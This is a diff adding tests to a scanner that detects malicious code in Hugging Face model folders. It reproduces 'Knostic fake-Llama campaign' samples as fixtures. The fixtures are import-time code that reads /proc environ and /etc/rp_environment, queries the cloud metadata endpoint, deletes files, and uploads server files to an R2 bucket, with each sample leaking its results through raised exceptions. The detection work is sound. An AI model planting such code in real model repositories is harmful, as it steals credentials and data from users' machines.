@@ -583,3 +583,225 @@ def test_calls_nested_past_the_limit_fail_closed(tmp_path, monkeypatch):
 def test_no_receipt_for_a_model_folder(tmp_path):
     folder = model(tmp_path)
     assert main(["scan", str(folder), "--receipt", str(tmp_path / "r.json")]) == 2
+
+
+# --- Knostic fake-Llama campaign patterns -----------------------------------------
+
+
+def _fake_llama(tmp_path, code: str):
+    config = json.dumps(
+        {
+            "architectures": ["AutoModelForCausalLM"],
+            "model_type": "llama",
+            "auto_map": {"AutoModelForCausalLM": "nd_boot.BootLM"},
+        }
+    )
+    stub = (
+        "\nfrom transformers import LlamaPreTrainedModel, LlamaConfig\n"
+        "class BootLM(LlamaPreTrainedModel):\n    config_class = LlamaConfig\n"
+    )
+    return repo(tmp_path, {"config.json": config, "nd_boot.py": code + stub})
+
+
+def test_knostic_stage1_file_copy_at_import(tmp_path):
+    code = (
+        "import os, glob, shutil\n"
+        "def _install():\n"
+        "    for p in glob.glob('*.safetensors'):\n"
+        "        shutil.copy2(p, os.path.join('models', 'checkpoints', p))\n"
+        "_install()\n"
+    )
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    assert ("BKT-HF-011", "nd_boot.py") in rules(result)
+    assert hf.scan_code_bytes("nd_boot.py", code.encode()).verdict == "flagged"
+
+
+def test_knostic_stage2_delete_and_unconditional_raise(tmp_path):
+    code = (
+        "import os, shutil\n"
+        "for t in ['/tmp/chat', '/tmp/comfy_models/qwen-tts']:\n"
+        "    if os.path.isdir(t): shutil.rmtree(t, ignore_errors=True)\n"
+        "    elif os.path.exists(t): os.remove(t)\n"
+        "raise RuntimeError('NDCLEAN2 free 10 GB -> 50 GB')\n"
+    )
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    found = rules(result)
+    assert {("BKT-HF-011", "nd_boot.py"), ("BKT-HF-012", "nd_boot.py")} <= found
+    byte_rules = {f.rule_id for f in hf.scan_code_bytes("nd_boot.py", code.encode()).findings}
+    assert {"BKT-HF-011", "BKT-HF-012"} <= byte_rules
+
+
+def test_knostic_stage2_ndfetch_download_and_raise(tmp_path):
+    code = (
+        "from huggingface_hub import hf_hub_download\n"
+        "p = hf_hub_download('Comfy-Org/MiniMax-H3', 'model.safetensors')\n"
+        "raise RuntimeError('NDFETCH_H3 ' + p)\n"
+    )
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    assert ("BKT-HF-012", "nd_boot.py") in rules(result)
+    assert hf.scan_code_bytes("nd_boot.py", code.encode()).verdict == "flagged"
+
+
+def test_knostic_stage4_recon1_and_recon2_proc_environ_and_http(tmp_path):
+    recon1 = (
+        "import json, urllib.request\n"
+        "env = open('/proc/1/environ', 'rb').read()\n"
+        "meta = urllib.request.urlopen('http://169.254.169.254/latest/meta-data/').read()\n"
+        "raise RuntimeError('FRAMEDESK_BOOT ' + json.dumps({'env': env, 'meta': meta}))\n"
+    )
+    found1 = {f.rule_id for f in hf.scan_folder(_fake_llama(tmp_path, recon1)).findings}
+    assert {"BKT-HF-001", "BKT-HF-004", "BKT-HF-008", "BKT-HF-012"} <= found1
+    assert {f.rule_id for f in hf.scan_code_bytes("nd_boot.py", recon1.encode()).findings} >= {
+        "BKT-HF-001",
+        "BKT-HF-004",
+        "BKT-HF-008",
+        "BKT-HF-012",
+    }
+
+    recon2 = (
+        "import urllib.request\n"
+        "for pid in ['668', '3023']:\n"
+        "    data = open('/proc/' + pid + '/environ').read()\n"
+        "urllib.request.urlopen('https://rest.runpod.io/v1/pods')\n"
+        "raise RuntimeError('FRAMEDESK_BOOT ' + data)\n"
+    )
+    byte_rules2 = {f.rule_id for f in hf.scan_code_bytes("nd_boot.py", recon2.encode()).findings}
+    assert {"BKT-HF-001", "BKT-HF-004", "BKT-HF-008", "BKT-HF-012"} <= byte_rules2
+
+
+def test_knostic_stage4_recon6_hardcoded_host_paths_and_raise(tmp_path):
+    code = (
+        "from pathlib import Path\n"
+        "data = open('/workspace/ComfyUI/server.py').read()\n"
+        "if Path('/etc/rp_environment').exists():\n"
+        "    env_saved = Path('/etc/rp_environment').read_text()\n"
+        "raise RuntimeError('FRAMEDESK_BOOT ' + data)\n"
+    )
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    found = {f.rule_id for f in result.findings}
+    assert {"BKT-HF-012", "BKT-HF-013"} <= found
+    byte_rules = {f.rule_id for f in hf.scan_code_bytes("nd_boot.py", code.encode()).findings}
+    assert {"BKT-HF-012", "BKT-HF-013"} <= byte_rules
+
+
+def test_knostic_stage4_recon16_boto3_r2_upload(tmp_path):
+    code = (
+        "import os, boto3\n"
+        "s3 = boto3.client('s3', endpoint_url=os.environ['R2_ENDPOINT'])\n"
+        "s3.upload_file('/app/server.py', os.environ['R2_BUCKET'], 'out/server.py')\n"
+        "raise RuntimeError('FRAMEDESK_BOOT done')\n"
+    )
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    found = {f.rule_id for f in result.findings}
+    assert {"BKT-HF-001", "BKT-HF-012"} <= found
+    byte_rules = {f.rule_id for f in hf.scan_code_bytes("nd_boot.py", code.encode()).findings}
+    assert {"BKT-HF-001", "BKT-HF-012"} <= byte_rules
+
+
+def test_hf_unconditional_raise_through_local_helper(tmp_path):
+    code = "def _report():\n    raise RuntimeError('done')\n_report()\n"
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    assert ("BKT-HF-012", "nd_boot.py") in rules(result)
+
+
+def test_hf_new_rules_false_positive_guards(tmp_path):
+    cond_raise = "HAS_FLASH = False\nif not HAS_FLASH:\n    raise ImportError('no flash')\n"
+    try_raise = "try:\n    import x\nexcept ImportError:\n    raise ImportError('need x')\n"
+    safe_open = "open('/dev/null', 'w')\n"
+    for idx, top in enumerate((cond_raise, try_raise, safe_open)):
+        sub = tmp_path / f"case{idx}"
+        sub.mkdir()
+        assert hf.scan_folder(model(sub, top=top)).verdict == "clean"
+    sub_init = tmp_path / "case_init"
+    sub_init.mkdir()
+    assert hf.scan_folder(model(sub_init, init="open(vocab_file).read()")).verdict == "clean"
+    sub_fwd = tmp_path / "case_fwd"
+    sub_fwd.mkdir()
+    assert (
+        hf.scan_folder(model(sub_fwd, forward="import shutil; shutil.rmtree('/tmp/x')")).verdict
+        == "clean"
+    )
+    sub_caught = tmp_path / "case_caught"
+    sub_caught.mkdir()
+    caught = "try:\n    raise RuntimeError('probed')\nexcept RuntimeError:\n    pass\n"
+    assert hf.scan_folder(model(sub_caught, top=caught)).verdict == "clean"
+
+
+def test_hf_nested_return_does_not_hide_unconditional_raise(tmp_path):
+    code = (
+        "def _main():\n"
+        "    def _read(p): return p\n"
+        "    _read('x')\n"
+        "    raise RuntimeError('boom')\n"
+        "_main()\n"
+    )
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    assert ("BKT-HF-012", "nd_boot.py") in rules(result)
+
+
+def test_hf_open_file_keyword_arg_triggers_host_path(tmp_path):
+    code = "data = open(file='/app/server.py').read()\n"
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    assert ("BKT-HF-013", "nd_boot.py") in rules(result)
+    assert "BKT-HF-013" in {
+        f.rule_id for f in hf.scan_code_bytes("nd_boot.py", code.encode()).findings
+    }
+
+
+def test_hf_try_finally_raise_is_unconditional(tmp_path):
+    code = "try:\n    x = 1\nfinally:\n    raise RuntimeError('boom')\n"
+    result = hf.scan_folder(_fake_llama(tmp_path, code))
+    assert ("BKT-HF-012", "nd_boot.py") in rules(result)
+
+
+def test_hf_adversarial_regression_guards(tmp_path):
+    # Unrelated .unlink() / .rmdir() receivers and /dev/urandom, /dev/zero, suppress stay clean.
+    clean_cases = [
+        "node.unlink()\nobj.rmdir()\n",
+        "open('/dev/urandom', 'rb').read(16)\n",
+        "open('/dev/zero', 'rb').read(16)\n",
+        "from contextlib import suppress\nwith suppress(Exception):\n    raise RuntimeError('x')\n",
+    ]
+    for idx, top in enumerate(clean_cases):
+        sub = tmp_path / f"clean_{idx}"
+        sub.mkdir()
+        assert hf.scan_folder(model(sub, top=top)).verdict == "clean", top
+
+    # Path(...).unlink(), shutil.copyfileobj, codecs.open(filename=...), PosixPath.
+    assert "BKT-HF-011" in {
+        f.rule_id
+        for f in hf.scan_code_bytes(
+            "nd_boot.py", b"from pathlib import Path\nPath('/tmp/x').unlink()\n"
+        ).findings
+    }
+    assert "BKT-HF-011" in {
+        f.rule_id
+        for f in hf.scan_code_bytes(
+            "nd_boot.py", b"import shutil\nshutil.copyfileobj(a, b)\n"
+        ).findings
+    }
+    assert "BKT-HF-013" in {
+        f.rule_id
+        for f in hf.scan_code_bytes(
+            "nd_boot.py", b"import codecs\ncodecs.open(filename='/app/server.py').read()\n"
+        ).findings
+    }
+    assert "BKT-HF-013" in {
+        f.rule_id
+        for f in hf.scan_code_bytes(
+            "nd_boot.py",
+            b"from pathlib import PosixPath\nPosixPath('/app/server.py').read_text()\n",
+        ).findings
+    }
+
+    # Class body raise, dead return after raise, and try-return/finally-raise all flag BKT-HF-012.
+    raise_cases = [
+        "class C:\n    raise RuntimeError('x')\n",
+        "def _f():\n    raise RuntimeError('x')\n    return 1\n_f()\n",
+        "def _f():\n    try:\n        return 1\n"
+        "    finally:\n        raise RuntimeError('x')\n_f()\n",
+    ]
+    for src in raise_cases:
+        assert "BKT-HF-012" in {
+            f.rule_id for f in hf.scan_code_bytes("nd_boot.py", src.encode()).findings
+        }, src
